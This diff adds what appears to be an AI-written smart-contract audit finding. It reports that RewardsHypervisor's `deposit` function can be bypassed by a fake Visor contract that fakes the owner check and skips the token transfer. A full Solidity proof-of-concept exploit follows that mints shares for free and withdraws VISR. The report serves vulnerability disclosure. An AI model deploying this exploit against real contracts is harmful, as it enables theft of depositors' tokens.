@@ -1,0 +1,51 @@
+Based on the analysis of the provided smart contracts, here is the access control issue found:
+
+1. Function `deposit` (line 45-69 in `contracts/RewardsHypervisor.sol`) has an access control issue. 
+**Reason:** The `deposit` function checks if the `from` address is a contract using `isContract(from)`. If it is, the function assumes `from` is a legitimate `Visor` contract and relies on `IVisor(from).owner() == msg.sender` for authorization and `IVisor(from).delegatedTransferERC20` to transfer tokens. However, an attacker can deploy a malicious contract that implements the `IVisor` interface such that its `owner()` function returns the attacker's address and its `delegatedTransferERC20` function does nothing. By passing this malicious contract as the `from` parameter, the attacker satisfies the access control check and bypasses the actual token transfer, while still receiving the minted `vvisr` shares. This allows the attacker to steal `visr` tokens from the hypervisor by subsequently calling `withdraw`.
+
+**Proof of Concept:**
+```solidity
+// SPDX-License-Identifier: MIT
+pragma solidity 0.7.6;
+
+interface IVisor {
+    function owner() external returns(address);
+    function delegatedTransferERC20( address token, address to, uint256 amount) external;
+}
+
+contract MaliciousVisor is IVisor {
+    address public creator;
+
+    constructor() {
+        creator = msg.sender;
+    }
+
+    // Returns the attacker's address to bypass the access control check
+    function owner() external view override returns(address) {
+        return creator;
+    }
+
+    // Does nothing to bypass the token transfer
+    function delegatedTransferERC20(address, address, uint256) external override {}
+}
+
+contract Attack {
+    RewardsHypervisor hypervisor;
+
+    constructor(address _hypervisor) {
+        hypervisor = RewardsHypervisor(_hypervisor);
+    }
+
+    function attack(uint256 depositAmount) external {
+        MaliciousVisor maliciousVisor = new MaliciousVisor();
+        
+        // Deposit using the malicious contract as `from`
+        // This will mint vVISR to this contract without transferring any VISR
+        hypervisor.deposit(depositAmount, payable(address(maliciousVisor)), address(this));
+        
+        // Withdraw to steal VISR from the hypervisor
+        uint256 shares = vVISR(hypervisor.vvisr()).balanceOf(address(this));
+        hypervisor.withdraw(shares, address(this), payable(address(this)));
+    }
+}
+```
